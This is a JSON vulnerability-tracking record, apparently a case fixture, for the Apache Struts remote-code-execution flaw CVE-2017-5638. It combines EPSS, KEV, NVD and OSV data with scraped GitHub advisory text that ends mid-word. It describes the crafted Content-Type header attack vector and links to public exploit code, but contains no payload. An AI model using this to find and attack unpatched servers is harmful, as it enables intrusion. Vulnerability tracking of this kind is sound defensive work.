@@ -1,0 +1,885 @@
+{
+  "advisory_id": "GHSA-j77q-2qqg-6989",
+  "case_id": "struts2-ognl",
+  "epss": {
+    "cve_id": "CVE-2017-5638",
+    "percentile": 0.99989,
+    "probability": 0.99994,
+    "score_date": "2026-12-11"
+  },
+  "kev": {
+    "cve_id": "CVE-2017-5638",
+    "date_added": "2021-11-03",
+    "due_date": "2022-05-03",
+    "name": "Apache Struts Remote Code Execution Vulnerability",
+    "ransomware_use": true
+  },
+  "nvd": {
+    "format": "NVD_CVE",
+    "resultsPerPage": 1,
+    "startIndex": 0,
+    "timestamp": "2026-12-12T06:36:44.606",
+    "totalResults": 1,
+    "version": "2.0",
+    "vulnerabilities": [
+      {
+        "cve": {
+          "id": "CVE-2017-5638",
+          "lastModified": "2026-06-17T01:20:54.013",
+          "published": "2017-03-11T02:59:00.150",
+          "references": [
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "http://blog.talosintelligence.com/2017/03/apache-0-day-exploited.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "http://blog.trendmicro.com/trendlabs-security-intelligence/cve-2017-5638-apache-struts-vulnerability-remote-code-execution/"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "http://www.arubanetworks.com/assets/alert/ARUBA-PSA-2017-002.txt"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Press/Media Coverage",
+                "Third Party Advisory"
+              ],
+              "url": "http://www.eweek.com/security/apache-struts-vulnerability-under-attack.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Patch",
+                "Third Party Advisory"
+              ],
+              "url": "http://www.oracle.com/technetwork/security-advisory/cpujul2017-3236622.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "http://www.securityfocus.com/bid/96729"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "http://www.securitytracker.com/id/1037973"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Press/Media Coverage"
+              ],
+              "url": "https://arstechnica.com/security/2017/03/critical-vulnerability-under-massive-attack-imperils-high-impact-sites/"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://cwiki.apache.org/confluence/display/WW/S2-045"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://cwiki.apache.org/confluence/display/WW/S2-046"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://exploit-db.com/exploits/41570"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=352306493971e7d5a756d61780d57a76eb1f519a"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=6b8272ce47160036ed120a48345d9aa884477228"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit"
+              ],
+              "url": "https://github.com/mazen160/struts-pwn"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Issue Tracking"
+              ],
+              "url": "https://github.com/rapid7/metasploit-framework/issues/8064"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03733en_us"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03749en_us"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbhf03723en_us"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "https://isc.sans.edu/diary/22169"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "https://nmap.org/nsedoc/scripts/http-vuln-cve2017-5638.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link",
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://packetstormsecurity.com/files/141494/S2-45-poc.py.txt"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://security.netapp.com/advisory/ntap-20170310-0001/"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://struts.apache.org/docs/s2-045.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://struts.apache.org/docs/s2-046.html"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://support.lenovo.com/us/en/product_security/len-14200"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory"
+              ],
+              "url": "https://twitter.com/theog150/status/841146956135124993"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://www.exploit-db.com/exploits/41614/"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://www.imperva.com/blog/2017/03/cve-2017-5638-new-remote-code-execution-rce-vulnerability-in-apache-struts-2/"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Third Party Advisory",
+                "US Government Resource"
+              ],
+              "url": "https://www.kb.cert.org/vuls/id/834067"
+            },
+            {
+              "source": "security@apache.org",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://www.symantec.com/security-center/network-protection-security-advisories/SA145"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "http://blog.talosintelligence.com/2017/03/apache-0-day-exploited.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "http://blog.trendmicro.com/trendlabs-security-intelligence/cve-2017-5638-apache-struts-vulnerability-remote-code-execution/"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "http://www.arubanetworks.com/assets/alert/ARUBA-PSA-2017-002.txt"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Press/Media Coverage",
+                "Third Party Advisory"
+              ],
+              "url": "http://www.eweek.com/security/apache-struts-vulnerability-under-attack.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Patch",
+                "Third Party Advisory"
+              ],
+              "url": "http://www.oracle.com/technetwork/security-advisory/cpujul2017-3236622.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "http://www.securityfocus.com/bid/96729"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "http://www.securitytracker.com/id/1037973"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Press/Media Coverage"
+              ],
+              "url": "https://arstechnica.com/security/2017/03/critical-vulnerability-under-massive-attack-imperils-high-impact-sites/"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://cwiki.apache.org/confluence/display/WW/S2-045"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://cwiki.apache.org/confluence/display/WW/S2-046"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://exploit-db.com/exploits/41570"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=352306493971e7d5a756d61780d57a76eb1f519a"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=6b8272ce47160036ed120a48345d9aa884477228"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit"
+              ],
+              "url": "https://github.com/mazen160/struts-pwn"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Issue Tracking"
+              ],
+              "url": "https://github.com/rapid7/metasploit-framework/issues/8064"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03733en_us"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03749en_us"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbhf03723en_us"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "https://isc.sans.edu/diary/22169"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mailing List"
+              ],
+              "url": "https://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922%40%3Cannounce.apache.org%3E"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory"
+              ],
+              "url": "https://nmap.org/nsedoc/scripts/http-vuln-cve2017-5638.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link",
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://packetstormsecurity.com/files/141494/S2-45-poc.py.txt"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://security.netapp.com/advisory/ntap-20170310-0001/"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://struts.apache.org/docs/s2-045.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Mitigation",
+                "Vendor Advisory"
+              ],
+              "url": "https://struts.apache.org/docs/s2-046.html"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://support.lenovo.com/us/en/product_security/len-14200"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link",
+                "Third Party Advisory"
+              ],
+              "url": "https://twitter.com/theog150/status/841146956135124993"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Exploit",
+                "Third Party Advisory",
+                "VDB Entry"
+              ],
+              "url": "https://www.exploit-db.com/exploits/41614/"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory"
+              ],
+              "url": "https://www.imperva.com/blog/2017/03/cve-2017-5638-new-remote-code-execution-rce-vulnerability-in-apache-struts-2/"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Third Party Advisory",
+                "US Government Resource"
+              ],
+              "url": "https://www.kb.cert.org/vuls/id/834067"
+            },
+            {
+              "source": "af854a3a-2127-422b-91ae-364da2661108",
+              "tags": [
+                "Broken Link"
+              ],
+              "url": "https://www.symantec.com/security-center/network-protection-security-advisories/SA145"
+            },
+            {
+              "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0",
+              "tags": [
+                "US Government Resource"
+              ],
+              "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2017-5638"
+            }
+          ],
+          "vulnStatus": "Analyzed"
+        }
+      }
+    ]
+  },
+  "osv_record": {
+    "affected": [
+      {
+        "database_specific": {
+          "last_known_affected_version_range": "<= 2.3.31",
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2018/10/GHSA-j77q-2qqg-6989/GHSA-j77q-2qqg-6989.json"
+        },
+        "package": {
+          "ecosystem": "Maven",
+          "name": "org.apache.struts:struts2-core",
+          "purl": "pkg:maven/org.apache.struts/struts2-core"
+        },
+        "ranges": [
+          {
+            "events": [
+              {
+                "introduced": "2.3.0"
+              },
+              {
+                "fixed": "2.3.32"
+              }
+            ],
+            "type": "ECOSYSTEM"
+          }
+        ],
+        "versions": [
+          "2.3.1",
+          "2.3.1.1",
+          "2.3.1.2",
+          "2.3.12",
+          "2.3.14",
+          "2.3.14.1",
+          "2.3.14.2",
+          "2.3.14.3",
+          "2.3.15",
+          "2.3.15.1",
+          "2.3.15.2",
+          "2.3.15.3",
+          "2.3.16",
+          "2.3.16.1",
+          "2.3.16.2",
+          "2.3.16.3",
+          "2.3.20",
+          "2.3.20.1",
+          "2.3.20.3",
+          "2.3.24",
+          "2.3.24.1",
+          "2.3.24.3",
+          "2.3.28",
+          "2.3.28.1",
+          "2.3.29",
+          "2.3.3",
+          "2.3.30",
+          "2.3.31",
+          "2.3.4",
+          "2.3.4.1",
+          "2.3.7",
+          "2.3.8"
+        ]
+      },
+      {
+        "database_specific": {
+          "last_known_affected_version_range": "<= 2.5.10",
+          "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2018/10/GHSA-j77q-2qqg-6989/GHSA-j77q-2qqg-6989.json"
+        },
+        "package": {
+          "ecosystem": "Maven",
+          "name": "org.apache.struts:struts2-core",
+          "purl": "pkg:maven/org.apache.struts/struts2-core"
+        },
+        "ranges": [
+          {
+            "events": [
+              {
+                "introduced": "2.5.0"
+              },
+              {
+                "fixed": "2.5.10.1"
+              }
+            ],
+            "type": "ECOSYSTEM"
+          }
+        ],
+        "versions": [
+          "2.5",
+          "2.5.1",
+          "2.5.10",
+          "2.5.2",
+          "2.5.5",
+          "2.5.8"
+        ]
+      }
+    ],
+    "aliases": [
+      "CVE-2017-5638"
+    ],
+    "database_specific": {
+      "cwe_ids": [
+        "CWE-20",
+        "CWE-755"
+      ],
+      "github_reviewed": true,
+      "github_reviewed_at": "2020-06-16T21:42:23Z",
+      "nvd_published_at": "2017-03-11T02:59:00Z",
+      "severity": "CRITICAL"
+    },
+    "details": "Apache Struts versions prior to 2.3.32 and 2.5.10.1 contain incorrect exception handling and error-message generation during file-upload attempts using the Jakarta Multipart parser, which allows remote attackers to execute arbitrary commands via a crafted Content-Type, Content-Disposition, or Content-Length HTTP header, as exploited in the wild in March 2017 with a Content-Type header containing a #cmd= string.",
+    "id": "GHSA-j77q-2qqg-6989",
+    "modified": "2025-10-22T19:26:35.824413Z",
+    "published": "2018-10-18T19:24:26Z",
+    "references": [
+      {
+        "type": "ADVISORY",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2017-5638"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/rapid7/metasploit-framework/issues/8064"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/apache/struts/commit/b06dd50af2a3319dd896bf5c2f4972d2b772cf2b"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/apache/struts/commit/352306493971e7d5a756d61780d57a76eb1f519a"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c@%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922%40%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922@%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "https://nmap.org/nsedoc/scripts/http-vuln-cve2017-5638.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://packetstormsecurity.com/files/141494/S2-45-poc.py.txt"
+      },
+      {
+        "type": "WEB",
+        "url": "https://security.netapp.com/advisory/ntap-20170310-0001"
+      },
+      {
+        "type": "WEB",
+        "url": "https://struts.apache.org/docs/s2-045.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://struts.apache.org/docs/s2-046.html"
+      },
+      {
+        "type": "WEB",
+        "url": "https://support.lenovo.com/us/en/product_security/len-14200"
+      },
+      {
+        "type": "WEB",
+        "url": "https://twitter.com/theog150/status/841146956135124993"
+      },
+      {
+        "type": "WEB",
+        "url": "https://web.archive.org/web/20170311203630/http://www.securityfocus.com/bid/96729"
+      },
+      {
+        "type": "WEB",
+        "url": "https://web.archive.org/web/20170921030226/http://www.securitytracker.com/id/1037973"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2017-5638"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.exploit-db.com/exploits/41614"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.imperva.com/blog/2017/03/cve-2017-5638-new-remote-code-execution-rce-vulnerability-in-apache-struts-2"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.kb.cert.org/vuls/id/834067"
+      },
+      {
+        "type": "WEB",
+        "url": "https://www.symantec.com/security-center/network-protection-security-advisories/SA145"
+      },
+      {
+        "type": "WEB",
+        "url": "https://arstechnica.com/security/2017/03/critical-vulnerability-under-massive-attack-imperils-high-impact-sites"
+      },
+      {
+        "type": "WEB",
+        "url": "https://cwiki.apache.org/confluence/display/WW/S2-045"
+      },
+      {
+        "type": "WEB",
+        "url": "https://cwiki.apache.org/confluence/display/WW/S2-046"
+      },
+      {
+        "type": "WEB",
+        "url": "https://exploit-db.com/exploits/41570"
+      },
+      {
+        "type": "WEB",
+        "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=352306493971e7d5a756d61780d57a76eb1f519a"
+      },
+      {
+        "type": "WEB",
+        "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=6b8272ce47160036ed120a48345d9aa884477228"
+      },
+      {
+        "type": "WEB",
+        "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git;a=commit;h=352306493971e7d5a756d61780d57a76eb1f519a"
+      },
+      {
+        "type": "WEB",
+        "url": "https://git1-us-west.apache.org/repos/asf?p=struts.git;a=commit;h=6b8272ce47160036ed120a48345d9aa884477228"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://github.com/advisories/GHSA-j77q-2qqg-6989"
+      },
+      {
+        "type": "PACKAGE",
+        "url": "https://github.com/apache/struts"
+      },
+      {
+        "type": "WEB",
+        "url": "https://github.com/mazen160/struts-pwn"
+      },
+      {
+        "type": "WEB",
+        "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03733en_us"
+      },
+      {
+        "type": "WEB",
+        "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03749en_us"
+      },
+      {
+        "type": "WEB",
+        "url": "https://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbhf03723en_us"
+      },
+      {
+        "type": "WEB",
+        "url": "https://isc.sans.edu/diary/22169"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7%40%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7@%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "https://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c%40%3Cannounce.apache.org%3E"
+      },
+      {
+        "type": "WEB",
+        "url": "http://blog.talosintelligence.com/2017/03/apache-0-day-exploited.html"
+      },
+      {
+        "type": "WEB",
+        "url": "http://blog.trendmicro.com/trendlabs-security-intelligence/cve-2017-5638-apache-struts-vulnerability-remote-code-execution"
+      },
+      {
+        "type": "WEB",
+        "url": "http://www.arubanetworks.com/assets/alert/ARUBA-PSA-2017-002.txt"
+      },
+      {
+        "type": "WEB",
+        "url": "http://www.eweek.com/security/apache-struts-vulnerability-under-attack.html"
+      },
+      {
+        "type": "WEB",
+        "url": "http://www.oracle.com/technetwork/security-advisory/cpujul2017-3236622.html"
+      },
+      {
+        "type": "WEB",
+        "url": "http://www.securityfocus.com/bid/96729"
+      },
+      {
+        "type": "WEB",
+        "url": "http://www.securitytracker.com/id/1037973"
+      }
+    ],
+    "schema_version": "1.9.0",
+    "severity": [
+      {
+        "score": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H/E:H",
+        "type": "CVSS_V3"
+      }
+    ],
+    "summary": "Apache Struts vulnerable to remote arbitrary command execution due to improper input validation"
+  },
+  "pages": {
+    "https://exploit-db.com/exploits/41570": {
+      "redirect_to": "https://www.exploit-db.com/exploits/41570"
+    },
+    "https://github.com/advisories/GHSA-j77q-2qqg-6989": {
+      "text": "Apache Struts vulnerable to remote arbitrary command execution due to improper input validation \u00b7 CVE-2017-5638 \u00b7 GitHub Advisory Database \u00b7 GitHubmaven\n\nApache Struts vulnerable to remote arbitrary command execution due to improper input validation\nCritical severity\nGitHub Reviewed\nPublished\nOct 18, 2018\nto the GitHub Advisory Database\n\u2022\nUpdated Oct 22, 2025\nPackage\norg.apache.struts:struts2-core\n(Maven)\nAffected versions\n>= 2.3.0, <= 2.3.31\n>= 2.5.0, <= 2.5.10\nPatched versions\n2.3.32\n2.5.10.1\nDescription\nApache Struts versions prior to 2.3.32 and 2.5.10.1 contain incorrect exception handling and error-message generation during file-upload attempts using the Jakarta Multipart parser, which allows remote attackers to execute arbitrary commands via a crafted Content-Type, Content-Disposition, or Content-Length HTTP header, as exploited in the wild in March 2017 with a Content-Type header containing a #cmd= string.\nReferences\nhttps://nvd.nist.gov/vuln/detail/CVE-2017-5638\nrapid7/metasploit-framework#8064\nhttps://cwiki.apache.org/confluence/display/WW/S2-045\nhttps://cwiki.apache.org/confluence/display/WW/S2-046\nhttps://exploit-db.com/exploits/41570\nhttps://git1-us-west.apache.org/repos/asf?p=struts.git;a=commit;h=352306493971e7d5a756d61780d57a76eb1f519a\nhttps://git1-us-west.apache.org/repos/asf?p=struts.git;a=commit;h=6b8272ce47160036ed120a48345d9aa884477228\nGHSA-j77q-2qqg-6989\nhttps://github.com/mazen160/struts-pwn\nhttps://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03733en_us\nhttps://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbgn03749en_us\nhttps://h20566.www2.hpe.com/hpsc/doc/public/display?docLocale=en_US&docId=emr_na-hpesbhf03723en_us\nhttps://isc.sans.edu/diary/22169\nhttps://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7@%3Cannounce.apache.org%3E\nhttps://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c@%3Cannounce.apache.org%3E\nhttps://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922@%3Cannounce.apache.org%3E\nhttps://nmap.org/nsedoc/scripts/http-vuln-cve2017-5638.html\nhttps://packetstormsecurity.com/files/141494/S2-45-poc.py.txt\nhttps://struts.apache.org/docs/s2-045.html\nhttps://struts.apache.org/docs/s2-046.html\nhttps://support.lenovo.com/us/en/product_security/len-14200\nhttps://twitter.com/theog150/status/841146956135124993\nhttps://www.kb.cert.org/vuls/id/834067\nhttps://www.symantec.com/security-center/network-protection-security-advisories/SA145\nhttp://blog.talosintelligence.com/2017/03/apache-0-day-exploited.html\nhttp://www.arubanetworks.com/assets/alert/ARUBA-PSA-2017-002.txt\nhttp://www.eweek.com/security/apache-struts-vulnerability-under-attack.html\nhttp://www.oracle.com/technetwork/security-advisory/cpujul2017-3236622.html\napache/struts@3523064\napache/struts@b06dd50\nhttps://web.archive.org/web/20170311203630/http://www.securityfocus.com/bid/96729\nhttps://web.archive.org/web/20170921030226/http://www.securitytracker.com/id/1037973\nhttps://lists.apache.org/thread.html/r90890afea72a9571d666820b2fe5942a0a5f86be406fa31da3dd0922%40%3Cannounce.apache.org%3E\nhttps://security.netapp.com/advisory/ntap-20170310-0001\nhttps://www.exploit-db.com/exploits/41614\nhttps://www.imperva.com/blog/2017/03/cve-2017-5638-new-remote-code-execution-rce-vulnerability-in-apache-struts-2\nhttps://arstechnica.com/security/2017/03/critical-vulnerability-under-massive-attack-imperils-high-impact-sites\nhttps://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=352306493971e7d5a756d61780d57a76eb1f519a\nhttps://git1-us-west.apache.org/repos/asf?p=struts.git%3Ba=commit%3Bh=6b8272ce47160036ed120a48345d9aa884477228\nhttps://lists.apache.org/thread.html/r1125f3044a0946d1e7e6f125a6170b58d413ebd4a95157e4608041c7%40%3Cannounce.apache.org%3E\nhttps://lists.apache.org/thread.html/r6d03e45b81eab03580cf7f8bb51cb3e9a1b10a2cc0c6a2d3cc92ed0c%40%3Cannounce.apache.org%3E\nhttp://blog.trendmicro.com/trendlabs-security-intelligence/cve-2017-5638-apache-struts-vulnerability-remote-code-execution\nhttp://www.securityfocus.com/bid/96729\nhttp://www.securitytracker.com/id/1037973\nhttps://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2017-5638\nPublished by the National Vulnerability Database\nMar 11, 2017\nPublished to the GitHub Advisory Database\nOct 18, 2018\nReviewed\nJun 16, 2020\nLast updated\nOct 22, 2025\nSeverity\nCritical\n10.0\nCVSS overall score\nThis score calculates overall vulnerability severity from 0 to 10 and is based on the Common Vulnerability Scoring System (CVSS).\n/ 10\nCVSS v3 base metrics\nAttack vector\nNetwork\nAttack complexity\nLow\nPrivileges required\nNone\nUser interaction\nNone\nScope\nChanged\nConfidentiality\nHigh\nIntegrity\nHigh\nAvailability\nHigh\nLearn more about base metrics\nCVSS v3 base metrics\nAttack vector:\nMore severe the more the remote (logically and physically) an attacker can be in order to exploit the vulnerability.\nAttack complexity:\nMore severe for the least complex attacks.\nPrivileges required:\nMore severe if no privileges are required.\nUser interaction:\nMore 